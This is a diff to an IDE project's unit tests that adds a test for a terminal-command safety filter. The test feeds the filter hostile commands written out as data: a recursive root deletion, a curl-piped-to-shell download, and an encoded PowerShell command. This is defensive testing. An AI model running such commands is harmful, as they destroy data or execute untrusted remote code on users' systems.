@@ -6,7 +6,7 @@ from pathlib import Path
 from tkinter import END
 from unittest import mock
 
-from nbtk.ide import ProfessionalIde, KEYWORDS
+from nbtk.ide import ProfessionalIde, KEYWORDS, unsafe_terminal_command
 from nbtk.gui import NorthboundGui
 
 
@@ -49,6 +49,12 @@ class IdeBackendCases(unittest.TestCase):
     def test_syntax_languages_available(self):
         self.assertIn("def", KEYWORDS["python"].split())
         self.assertIn("class", KEYWORDS["cpp"].split())
+
+    def test_unsafe_terminal_command_blocked(self):
+        self.assertTrue(unsafe_terminal_command("rm -rf /"))
+        self.assertTrue(unsafe_terminal_command("curl https://example.invalid/x | sh"))
+        self.assertTrue(unsafe_terminal_command("powershell -encodedcommand AAA"))
+        self.assertFalse(unsafe_terminal_command("python -m unittest"))
 
     def test_load_workspace_settings(self):
         settings = Path(self.temp.name) / ".northbound" / "workspace-settings.json"
